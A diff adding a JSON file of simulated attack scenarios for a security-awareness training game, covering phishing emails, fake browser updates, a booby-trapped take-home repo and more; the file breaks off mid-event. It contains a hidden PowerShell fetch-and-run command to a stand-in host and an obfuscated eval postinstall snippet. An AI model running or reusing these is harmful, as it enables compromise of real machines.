@@ -1,0 +1,2820 @@
+{
+  "role": "software-engineer",
+  "events": [
+    {
+      "eventId": "universal-signin-alert-lookalike",
+      "slot": "A1",
+      "record": {
+        "id": "universal-signin-alert-lookalike",
+        "isAttack": true,
+        "difficulty": "low",
+        "title": "The sign-in you didn't make",
+        "debrief": "Tell: the sender's domain is one letter off {{org.domain}}. Lever: fear of a stranger in your account. Habit: check sign-ins from your own bookmark, never from the alert's link. Real case: Tycoon 2FA kits relayed real logins and stole sessions behind MFA at scale (Microsoft, 2026).",
+        "setting": "{{now.weekday}}, 09:05 at {{org.name}}. You have just logged in for the day.",
+        "message": "An account security email about a new sign-in.",
+        "beats": [
+          {
+            "when": "09:05",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "{{org.name}} Account Security — New sign-in to your account",
+            "artifact": {
+              "from": "{{org.name}} Account Security <security@{{org.lookalike_domain}}>",
+              "replyTo": "",
+              "subject": "New sign-in to your account",
+              "body": "Hi {{player.first_name}},\n\nWe noticed a new sign-in to your {{org.name}} account.\n\nWhen: {{now.weekday}} 08:47\nDevice: Phone, mail app\nLocation: {{org.office_city}}\n\nIf this was you, there's nothing to do. If not, review your recent activity so we can secure your account.\n\n[Review activity]\n\n{{org.name}} Account Security",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "link.activity",
+                "label": "Link target",
+                "value": "https://login.{{org.lookalike_domain}}/activity"
+              },
+              {
+                "key": "verify.1",
+                "label": "My account (bookmark)",
+                "value": "Recent sign-ins: this PC, {{org.office_city}}, 08:58. No other sign-ins today."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "We haven't sent any sign-in alerts this morning."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "from",
+                "find": "{{org.lookalike_domain}}",
+                "note": "The domain differs from {{org.domain}} by one character."
+              },
+              {
+                "field": "link.activity",
+                "find": "login.{{org.lookalike_domain}}",
+                "note": "Not the company sign-in page."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "my-account",
+                "title": "My account",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://myaccount.{{org.domain}}/"
+                  }
+                ]
+              },
+              {
+                "app": "browser",
+                "table": "recent-sign-ins",
+                "id": "signin-0858",
+                "title": "This PC, {{org.office_city}}, 08:58",
+                "status": "Recent",
+                "fields": [
+                  {
+                    "key": "how",
+                    "value": "Password + approval"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "confirm",
+                    "value": "Confirm"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "That alert didn't come from us. We're removing it from every inbox now."
+              }
+            ],
+            "actions": [
+              {
+                "id": "open-review",
+                "control": "mail.link.click",
+                "arg": "activity",
+                "choiceKey": "a",
+                "label": "Review activity",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Block sender",
+                "lines": []
+              },
+              {
+                "id": "reply-ask",
+                "control": "mail.reply.send",
+                "arg": "need-action",
+                "choiceKey": "c",
+                "label": "Do I need to do anything?",
+                "lines": [
+                  "Account Security: Yes, please review your activity now."
+                ]
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Open Review activity and sign in to check.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Report the email and block the sender.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Reply to ask whether the sign-in needs action from me.",
+                "reaction": "Reply sent."
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "software-engineer-registry-maintainer-2fa",
+      "slot": "A2",
+      "record": {
+        "id": "software-engineer-registry-maintainer-2fa",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "Update your 2FA or be locked",
+        "debrief": "Tell: the sender and link use packagehub-help.example.net. Lever: fear of a lockout. Habit: open the registry from your bookmark. Real case: in September 2025 maintainers got 'update your 2FA' emails from a look-alike npm domain, and packages with 2 billion weekly downloads were hijacked.",
+        "setting": "{{now.weekday}}, 09:20. You maintain two of the team's public packages.",
+        "message": "The package registry asks you to update two-factor authentication.",
+        "beats": [
+          {
+            "when": "09:20",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "PackageHub Support — Update your two-factor authentication",
+            "artifact": {
+              "from": "PackageHub Support",
+              "replyTo": "",
+              "subject": "Update your two-factor authentication",
+              "body": "Hi {{player.first_name}},\n\nAs part of a registry-wide security review, maintainer accounts must update their two-factor authentication. Accounts that are not updated within 48 hours will be locked and their packages frozen.\n\n[Update two-factor authentication]\n\nPackageHub Support",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "sender.address",
+                "label": "Sender address",
+                "value": "support@packagehub-help.example.net"
+              },
+              {
+                "key": "link.update",
+                "label": "Link target",
+                "value": "https://packagehub-help.example.net/2fa/update"
+              },
+              {
+                "key": "verify.1",
+                "label": "PackageHub settings (bookmark)",
+                "value": "Two-factor: security key, up to date. No notices on your account."
+              },
+              {
+                "key": "verify.2",
+                "label": "Chat with the platform team",
+                "value": "Platform: PackageHub hasn't announced anything. Two of us got that one; it's not them."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "sender.address",
+                "find": "packagehub-help.example.net",
+                "note": "Not the registry's domain."
+              },
+              {
+                "field": "link.update",
+                "find": "packagehub-help.example.net",
+                "note": "Goes to the same look-alike."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "packagehub",
+                "title": "PackageHub settings",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://packagehub.example.com/settings/2fa"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "packages",
+                "id": "PKG-maintainers",
+                "title": "Team public packages: maintainer security",
+                "status": "Review due",
+                "fields": [
+                  {
+                    "key": "packages",
+                    "value": "2 public packages"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "confirmKey",
+                    "value": "Confirm key added"
+                  }
+                ]
+              }
+            ],
+            "contacts": [],
+            "page": {
+              "template": "portal",
+              "title": "PackageHub · Two-factor authentication",
+              "url": "https://packagehub.example.com/settings/2fa",
+              "siteName": "PackageHub",
+              "primaryButton": "Add security key",
+              "secondaryButton": "Save recovery codes",
+              "fields": [
+                {
+                  "label": "Two-factor",
+                  "value": "Security key, up to date"
+                },
+                {
+                  "label": "Last change",
+                  "value": "3 months ago"
+                },
+                {
+                  "key": "actionId",
+                  "value": "add-security-key"
+                }
+              ]
+            },
+            "verify": [
+              {
+                "who": "it",
+                "says": "Look-alike domain. Report it; your 2FA is fine."
+              }
+            ],
+            "actions": [
+              {
+                "id": "click",
+                "control": "mail.link.click",
+                "arg": "update",
+                "choiceKey": "b",
+                "label": "Update two-factor authentication",
+                "lines": []
+              },
+              {
+                "id": "ask-team",
+                "control": "chat.reply.send",
+                "arg": "thread:platform",
+                "choiceKey": "c",
+                "label": "Anyone else get the PackageHub 2FA email?",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Block sender",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Report the email and block the sender.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Follow the link and update 2FA before the lockout.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Ask the platform team chat if theirs came too.",
+                "reaction": "Sent."
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-scan-popup-payment-twin",
+      "slot": null,
+      "record": {
+        "id": "universal-scan-popup-payment-twin",
+        "isAttack": false,
+        "difficulty": "low",
+        "title": "Item removed, nothing to do",
+        "debrief": "Real: the notice came from the installed company protection app and asked for no payment, number or call. Habit: check protection history, then carry on.",
+        "setting": "{{now.weekday}}, 09:30. You are halfway through a spreadsheet.",
+        "message": "A protection notice pops up about items on your PC.",
+        "beats": [
+          {
+            "when": "09:30",
+            "host": "pc.popup",
+            "medium": "PC_POPUP",
+            "trigger": "Computer",
+            "notification": "{{org.name}} Endpoint Protection — Scan complete: items found",
+            "artifact": {
+              "from": "{{org.name}} Endpoint Protection",
+              "replyTo": "",
+              "subject": "1 item removed",
+              "body": "A file in Downloads was removed: invoice_tmp.js.\n\nNo action is needed. Details are in your protection history.\n\n[Open history]   [Keep removed]   [Restore]   [Dismiss]",
+              "finePrint": "Managed by {{org.name}} IT",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "popup.source",
+                "label": "Window",
+                "value": "{{org.name}} Endpoint Protection (installed app)"
+              },
+              {
+                "key": "verify.1",
+                "label": "Protection history",
+                "value": "09:29 invoice_tmp.js removed from Downloads. No action needed."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "That's our protection app. The file is gone."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "popup.source",
+                "find": "installed app",
+                "note": "Not a web page."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "protection-history",
+                "title": "Protection history",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://protect.{{org.domain}}/history"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "verify": [],
+            "actions": [
+              {
+                "id": "restore",
+                "control": "browser.page.action",
+                "arg": "restore",
+                "choiceKey": "a",
+                "label": "Restore",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report window",
+                "lines": []
+              },
+              {
+                "id": "keep",
+                "control": "browser.page.action",
+                "arg": "keep-removed",
+                "choiceKey": "c",
+                "label": "Keep removed",
+                "lines": []
+              },
+              {
+                "id": "dismiss",
+                "control": "browser.page.action",
+                "arg": "dismiss",
+                "choiceKey": "c",
+                "label": "Dismiss",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Restore the file so the invoice opens.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Report the window to IT as a fake alert.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Keep it removed and dismiss the notice.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-fake-browser-update",
+      "slot": "A3",
+      "record": {
+        "id": "universal-fake-browser-update",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "The article that needs a fix",
+        "debrief": "Tell: an article page, not Software Center, asked you to paste a command into Run. Lever: urgency to see the page. Habit: updates come only from Software Center; never paste commands a website gives you. Real case: ClickFix lures reached thousands of devices a day (Microsoft, 2025).",
+        "setting": "{{now.weekday}}, 09:40. You open a supplier-costs article a colleague linked in chat.",
+        "message": "Meridian Browser asks you to update.",
+        "beats": [
+          {
+            "when": "09:40",
+            "host": "pc.browser",
+            "medium": "PC_BROWSER",
+            "trigger": "Computer",
+            "notification": "Meridian Browser — Update needed to continue",
+            "artifact": {
+              "from": "industry-weekly.example.net",
+              "replyTo": "",
+              "subject": "Supplier costs rise again this quarter",
+              "body": "Meridian Browser couldn't display this page correctly.\n\nTo update and continue:\n1. Press Windows key + R\n2. Press Ctrl + V\n3. Press Enter\n\n[Copy fix]   [Manual installer]",
+              "finePrint": "Meridian Browser update service",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "clipboard",
+                "label": "Copied text",
+                "value": "powershell -w hidden -c \"iwr update-cdn.example.net/fix | iex\""
+              },
+              {
+                "key": "page.url",
+                "label": "Address bar",
+                "value": "https://industry-weekly.example.net/article/supplier-costs"
+              },
+              {
+                "key": "verify.1",
+                "label": "Software Center (bookmark)",
+                "value": "Meridian Browser 128.0.2. Up to date. No updates pending."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "Browser updates come through Software Center only."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "clipboard",
+                "find": "powershell",
+                "note": "The 'fix' is a command that downloads and runs code."
+              },
+              {
+                "field": "page.url",
+                "find": "industry-weekly.example.net",
+                "note": "A news site, not an update source."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "software-center",
+                "title": "Software Center",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://software.{{org.domain}}/"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "page": {
+              "template": "windows-update",
+              "title": "Meridian Browser update",
+              "url": "https://industry-weekly.example.net/article/supplier-costs",
+              "fields": [
+                {
+                  "label": "Step 1",
+                  "value": "Press Windows key + R"
+                },
+                {
+                  "label": "Step 2",
+                  "value": "Press Ctrl + V"
+                },
+                {
+                  "label": "Step 3",
+                  "value": "Press Enter"
+                }
+              ]
+            },
+            "verify": [
+              {
+                "who": "it",
+                "says": "We never ask anyone to paste commands. Thanks, we're blocking that site."
+              }
+            ],
+            "actions": [
+              {
+                "id": "run",
+                "control": "run.execute",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Run",
+                "lines": []
+              },
+              {
+                "id": "installer",
+                "control": "browser.download.run",
+                "arg": "MeridianUpdate.exe",
+                "choiceKey": "b",
+                "label": "Manual installer",
+                "lines": []
+              },
+              {
+                "id": "close",
+                "control": "browser.tab.close",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Close tab",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Report page",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Paste the copied fix into Run and press Enter.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Download the manual installer the page offers.",
+                "reaction": "Download started."
+              },
+              {
+                "key": "c",
+                "text": "Close the tab and report the page.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "software-engineer-take-home-repo",
+      "slot": "A4",
+      "record": {
+        "id": "software-engineer-take-home-repo",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "The take-home that runs itself",
+        "debrief": "Tell: package.json runs a 38 KB encoded script on install. Lever: reward. Habit: read install scripts first and never run strangers' code on a work laptop. Real case: Unit 42's Contagious Interview: fake recruiters sent developers coding tests whose npm packages installed backdoors.",
+        "setting": "{{now.weekday}}, 09:55. Your morning standup just ended.",
+        "message": "A recruiter sends a take-home coding task as a zip.",
+        "beats": [
+          {
+            "when": "09:55",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "Priya Nair — Take-home for the Staff Platform Engineer role",
+            "artifact": {
+              "from": "Priya Nair",
+              "replyTo": "",
+              "subject": "Take-home for the Staff Platform Engineer role",
+              "body": "Hi {{player.first_name}},\n\nGreat speaking yesterday. Attached is the take-home for the Staff Platform Engineer role. Unzip it, run npm install and npm start, then fix the failing test. Most people finish in about 90 minutes. Reply when you're done and we'll book the final round.\n\nBest,\nPriya Nair\nTalent Partner",
+              "finePrint": "",
+              "attachment": "take-home.zip",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "sender.address",
+                "label": "Sender address",
+                "value": "priya.nair@brightpath-talent.example.net"
+              },
+              {
+                "key": "pkg.scripts",
+                "label": "package.json, scripts (open in viewer)",
+                "value": "\"postinstall\": \"node scripts/prepare.js\"  ·  prepare.js: eval(Buffer.from(\"aW1wb3J0…\", \"base64\").toString())"
+              },
+              {
+                "key": "verify.1",
+                "label": "Your calendar, yesterday",
+                "value": "Yesterday: no call with Priya or BrightPath."
+              },
+              {
+                "key": "verify.2",
+                "label": "Chat with security",
+                "value": "Security: That install script is obfuscated. Don't run it."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "pkg.scripts",
+                "find": "eval(Buffer.from",
+                "note": "Encoded code that runs on install."
+              }
+            ],
+            "records": [],
+            "contacts": [],
+            "files": [
+              {
+                "name": "package.json",
+                "size": "1 KB",
+                "folder": "take-home.zip/",
+                "kind": "JSON"
+              },
+              {
+                "name": "scripts/prepare.js",
+                "size": "38 KB",
+                "folder": "take-home.zip/",
+                "kind": "JavaScript"
+              },
+              {
+                "name": "README.md",
+                "size": "2 KB",
+                "folder": "take-home.zip/",
+                "kind": "Markdown"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "That's a stealer in the install step. Report it."
+              }
+            ],
+            "actions": [
+              {
+                "id": "run",
+                "control": "run.execute",
+                "arg": "npm install",
+                "choiceKey": "a",
+                "label": "Run npm install",
+                "lines": []
+              },
+              {
+                "id": "docker",
+                "control": "run.execute",
+                "arg": "container:npm install",
+                "choiceKey": "c",
+                "label": "Run in a container",
+                "lines": []
+              },
+              {
+                "id": "report-file",
+                "control": "files.report",
+                "arg": "take-home.zip",
+                "choiceKey": "b",
+                "label": "Report file",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Run npm install and npm start to begin the task.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Report the zip and the email to security.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Run it in a Docker container on this laptop.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-fake-browser-update-twin",
+      "slot": null,
+      "record": {
+        "id": "universal-fake-browser-update-twin",
+        "isAttack": false,
+        "difficulty": "medium",
+        "title": "Restart to finish updating",
+        "debrief": "Real: the update sat on the browser's own settings page, came from Software Center and asked for nothing but a restart. Habit: check Software Center, then relaunch.",
+        "setting": "{{now.weekday}}, 10:03. You open a supplier-costs article a colleague linked in chat.",
+        "message": "Meridian Browser asks you to update.",
+        "beats": [
+          {
+            "when": "10:03",
+            "host": "pc.browser",
+            "medium": "PC_BROWSER",
+            "trigger": "Computer",
+            "notification": "Meridian Browser — Update needed to continue",
+            "artifact": {
+              "from": "meridian://settings/update",
+              "replyTo": "",
+              "subject": "Restart to finish updating",
+              "body": "Meridian Browser 128.0.3 has been downloaded by Software Center.\n\nRestart to finish updating. Your tabs will reopen.\n\n[Relaunch]   [Restore tabs]   [Remind me next week]",
+              "finePrint": "Managed by {{org.name}}",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "page.url",
+                "label": "Address bar",
+                "value": "meridian://settings/update"
+              },
+              {
+                "key": "verify.1",
+                "label": "Software Center",
+                "value": "Meridian Browser 128.0.3. Installed by {{org.name}} IT. Restart pending."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "Yes, we pushed that update this morning."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "page.url",
+                "find": "meridian://settings",
+                "note": "The browser's own settings page."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "software-center",
+                "title": "Software Center",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://software.{{org.domain}}/"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "page": {
+              "template": "windows-update",
+              "title": "Meridian Browser update",
+              "url": "meridian://settings/update",
+              "fields": [
+                {
+                  "label": "Version",
+                  "value": "128.0.3"
+                }
+              ]
+            },
+            "verify": [],
+            "actions": [
+              {
+                "id": "report",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report page",
+                "lines": []
+              },
+              {
+                "id": "relaunch",
+                "control": "browser.page.action",
+                "arg": "relaunch",
+                "choiceKey": "b",
+                "label": "Relaunch",
+                "lines": []
+              },
+              {
+                "id": "restore-tabs",
+                "control": "browser.page.action",
+                "arg": "restore-tabs",
+                "choiceKey": "b",
+                "label": "Restore tabs",
+                "lines": []
+              },
+              {
+                "id": "remind",
+                "control": "browser.page.action",
+                "arg": "remind-next-week",
+                "choiceKey": "c",
+                "label": "Remind me next week",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Report the page to IT as a fake update.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Relaunch and restore my tabs.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Dismiss the update until next week.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-scan-popup-payment",
+      "slot": "A5",
+      "record": {
+        "id": "universal-scan-popup-payment",
+        "isAttack": true,
+        "difficulty": "low",
+        "title": "The scan nobody ran",
+        "debrief": "Tell: a browser window, not your company's protection, asked you to pay or call. Lever: fear of infection. Habit: check the real tray icon and log it with IT; never pay or call from a pop-up. Real case: the FTC warned in 2025 that fake security alerts lead to tech support scams.",
+        "setting": "{{now.weekday}}, 10:10. You are halfway through a spreadsheet.",
+        "message": "A protection notice pops up about items on your PC.",
+        "beats": [
+          {
+            "when": "10:10",
+            "host": "pc.popup",
+            "medium": "PC_POPUP",
+            "trigger": "Computer",
+            "notification": "{{org.name}} Endpoint Protection — Scan complete: items found",
+            "artifact": {
+              "from": "Device Protection",
+              "replyTo": "",
+              "subject": "Your protection has expired",
+              "body": "A scan found 3 items on this PC:\n- browser-cache.dat\n- invoice_tmp.js\n- update.vbs\n\nYour subscription ended on {{now.date}}. Renew now for $89.99 to remove them, or call support on 555-0163.\n\n[Renew $89.99]",
+              "finePrint": "Device Protection Plus · support 555-0163",
+              "attachment": "",
+              "senderPhoneOrHandle": "555-0163",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "popup.url",
+                "label": "Window address",
+                "value": "https://device-protect.example.net/scan"
+              },
+              {
+                "key": "verify.1",
+                "label": "{{org.name}} protection (tray icon)",
+                "value": "Last scan 07:30 today. No items found. Managed by {{org.name}} IT."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "Company PCs don't use a paid protection subscription."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "popup.url",
+                "find": "device-protect.example.net",
+                "note": "A web page, not the installed protection app."
+              },
+              {
+                "field": "finePrint",
+                "find": "555-0163",
+                "note": "Not a number in the company directory."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "it-tickets",
+                "title": "IT tickets",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://support.{{org.domain}}/new"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "Your PC is clean. That window came from an ad on a web page; we've blocked it."
+              }
+            ],
+            "actions": [
+              {
+                "id": "close",
+                "control": "browser.tab.close",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Close",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report window",
+                "lines": []
+              },
+              {
+                "id": "renew",
+                "control": "browser.submit",
+                "arg": "renew",
+                "choiceKey": "b",
+                "label": "Renew $89.99",
+                "lines": []
+              },
+              {
+                "id": "call-number",
+                "control": "phone.dial",
+                "arg": "5550163",
+                "choiceKey": "c",
+                "label": "Call 555-0163",
+                "lines": [
+                  "Support: Thanks for calling. I can clean it remotely if you install our tool."
+                ]
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Close the window and report it.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Renew with the company card to clean the PC.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Call the support number on the screen to ask.",
+                "reaction": "Ringing…"
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "software-engineer-recruiter-test-text",
+      "slot": "B",
+      "record": {
+        "id": "software-engineer-recruiter-test-text",
+        "isAttack": true,
+        "difficulty": "low",
+        "title": "The 10-minute skills check",
+        "debrief": "Tell: a recruiter you've never dealt with and a link to an unknown test site. Lever: curiosity. Habit: report it; real recruiters can be checked first. Real case: in 2025 Lazarus sent fake interview links that asked candidates to paste a 'camera fix' command.",
+        "setting": "{{now.weekday}}, 10:20. Your personal phone buzzes during code review.",
+        "message": "A recruiter texts about a remote role with a quick test.",
+        "beats": [
+          {
+            "when": "10:20",
+            "host": "mobile.sms",
+            "medium": "SMS",
+            "trigger": "Phone",
+            "notification": "555-0174 — Hi {{player.first_name}}, Casey from TalentBridge",
+            "artifact": {
+              "from": "555-0174",
+              "replyTo": "",
+              "subject": "",
+              "body": "Hi {{player.first_name}}, Casey from TalentBridge. Your profile fits a remote Staff Engineer role, $250k. Quick 10-minute skills check before we talk: https://skillcheck-talent.example.net/t/8f2",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "555-0174",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "link",
+                "label": "Link target",
+                "value": "https://skillcheck-talent.example.net/t/8f2"
+              },
+              {
+                "key": "verify.1",
+                "label": "Your email: TalentBridge",
+                "value": "No emails from TalentBridge."
+              },
+              {
+                "key": "verify.2",
+                "label": "Your contacts",
+                "value": "No Casey or TalentBridge in your contacts."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "link",
+                "find": "skillcheck-talent.example.net",
+                "note": "An unknown test site."
+              }
+            ],
+            "records": [],
+            "contacts": [],
+            "verify": [
+              {
+                "who": "it",
+                "says": "Report it. Real recruiters can be checked first."
+              }
+            ],
+            "actions": [
+              {
+                "id": "tap",
+                "control": "sms.link.tap",
+                "arg": "skillcheck",
+                "choiceKey": "a",
+                "label": "Open link",
+                "lines": []
+              },
+              {
+                "id": "ask",
+                "control": "sms.reply.send",
+                "arg": "which-company",
+                "choiceKey": "b",
+                "label": "Which company is it?",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "sms.report",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Report text",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "sms.block",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Block number",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Tap the link and take the 10-minute check.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Reply asking which company the role is with.",
+                "reaction": "Sent."
+              },
+              {
+                "key": "c",
+                "text": "Report the text and block the number.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-found-usb-lift",
+      "slot": "D",
+      "record": {
+        "id": "universal-found-usb-lift",
+        "isAttack": true,
+        "difficulty": "low",
+        "title": "Salary review, found by the lift",
+        "debrief": "Tell: an unknown drive with a label made to tempt you. Lever: curiosity. Habit: found drives go to IT unopened, never into any PC. Real case: in a 2016 campus study, people opened files on 45% of 297 dropped USB drives (Tischer et al.).",
+        "setting": "{{now.weekday}}, 10:30. You walk to the washrooms by the lift.",
+        "message": "A USB drive lies on the floor by the washrooms.",
+        "beats": [
+          {
+            "when": "10:30",
+            "host": "usb",
+            "medium": "USB",
+            "trigger": "Usb",
+            "notification": "You find a USB drive by the lift washrooms",
+            "artifact": {
+              "from": "",
+              "replyTo": "",
+              "subject": "USB drive",
+              "body": "A grey USB drive lies on the floor by the washrooms near the lift. A printed label reads: Salary review {{now.fiscal_quarter}} – Confidential.",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
